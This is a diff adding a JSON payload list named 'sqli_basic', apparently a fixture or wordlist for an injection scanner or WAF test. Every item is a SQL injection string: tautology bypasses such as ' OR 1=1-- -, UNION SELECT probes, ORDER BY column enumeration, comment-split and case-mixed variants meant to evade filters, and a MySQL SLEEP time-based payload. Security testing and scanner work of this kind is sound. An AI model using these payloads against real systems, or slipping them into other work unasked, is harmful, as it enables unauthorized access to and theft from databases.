@@ -1,0 +1,15 @@
+{
+  "name": "sqli_basic",
+  "category": "sqli",
+  "items": [
+    { "label": "or_true_single", "value": "' OR 1=1-- -", "tags": ["baseline"] },
+    { "label": "or_true_double", "value": "\" OR \"1\"=\"1", "tags": ["baseline"] },
+    { "label": "id_eq_str", "value": "1' OR 'a'='a", "tags": ["baseline"] },
+    { "label": "union_probe_3", "value": "UNION SELECT 1,2,3", "tags": ["union"] },
+    { "label": "order_by_1", "value": "1' ORDER BY 1-- -", "tags": ["order_by"] },
+    { "label": "comment_split_union", "value": "UN/**/ION SE/**/LECT 1,2,3", "tags": ["comment_split"] },
+    { "label": "case_mix_union", "value": "UnIoN SeLeCt 1,2,3", "tags": ["case_mix"] },
+    { "label": "bool_true_str", "value": "' OR 'abc'='abc'-- -", "tags": ["boolean_based"] },
+    { "label": "mysql_sleep", "value": "' OR SLEEP(3)-- -", "tags": ["time_based", "mysql"] }
+  ]
+}
